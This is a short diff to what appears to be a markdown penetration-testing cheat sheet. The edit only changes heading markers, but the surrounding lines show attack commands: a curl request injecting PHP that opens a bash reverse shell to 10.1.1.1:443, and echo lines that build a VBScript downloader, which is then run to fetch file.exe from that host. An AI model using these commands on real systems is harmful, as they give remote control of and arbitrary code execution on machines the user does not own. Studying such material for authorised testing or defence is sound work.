@@ -78,7 +78,7 @@ curl -s --data "<? echo shell_exec('bash -i >& /dev/tcp/10.1.1.1/443 0>&1');?>" 
 
 ##### In Windows Environment
 
-# In reverse shell
+######In reverse shell
 echo strUrl = WScript.Arguments.Item(0) > wget.vbs
 echo StrFile = WScript.Arguments.Item(1) >> wget.vbs
 echo Const HTTPREQUEST_PROXYSETTING_DEFAULT = 0 >> wget.vbs
@@ -105,6 +105,6 @@ echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1,1))) >> wget.vbs
 echo Next >> wget.vbs
 echo ts.Close >> wget.vbs
 
-# Execute
+######Execute
 cscript wget.vbs http://10.1.1.1/file.exe file.exe
 
